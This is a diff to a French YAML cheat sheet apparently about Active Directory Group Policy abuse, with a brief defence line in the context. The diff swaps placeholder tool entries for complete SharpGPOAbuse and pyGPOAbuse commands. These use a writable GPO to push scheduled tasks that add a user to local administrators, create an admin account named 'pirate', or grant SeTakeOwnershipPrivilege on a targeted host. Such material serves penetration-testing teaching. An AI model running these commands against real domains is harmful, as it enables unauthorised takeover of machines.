@@ -35,5 +35,6 @@ sections:
       - "**Parade** : droits sur les GPO réservés aux admins GPO, audit de SYSVOL, `gpupdate` surveillé après incident."
   - titre: Outils
     points:
-      - "`SharpGPOAbuse --AddComputerTask --TaskName t --Author ADMIN --Command cmd.exe --Arguments /c payload --GPOName GPO-VULN`"
-      - "`pyGPOAbuse.py --addcomputertask --taskname t --cmd payload --gpo GPO-VULN`"
+
+      - "`SharpGPOAbuse.exe --AddComputerTask --TaskName 'Update' --Author 'DOMAINE\\Administrateur' --Command 'cmd.exe' --Arguments '/c net localgroup administrators utilisateur /add' --GPOName 'GPO-VULN'` — autres modes : `--AddLocalAdmin --UserAccount utilisateur --GPOName …`, `--AddUserRights --UserRights SeTakeOwnershipPrivilege --UserAccount …` ; `--FilterEnabled --TargetDnsName srv01.domaine.lab` pour un seul poste."
+      - "`python3 pygpoabuse.py domaine.lab/utilisateur:motdepasse -gpo-id <GUID_de_la_GPO> -dc-ip 10.0.0.10 -taskname SecurityUpdate -command 'net user pirate MotDePasse1! /add && net localgroup administrators pirate /add' -filter-enabled -target-dns-name srv01.domaine.lab` ; `--cleanup` retire la tâche ; `-gpo-name 'GPO-VULN'` à la place du GUID."
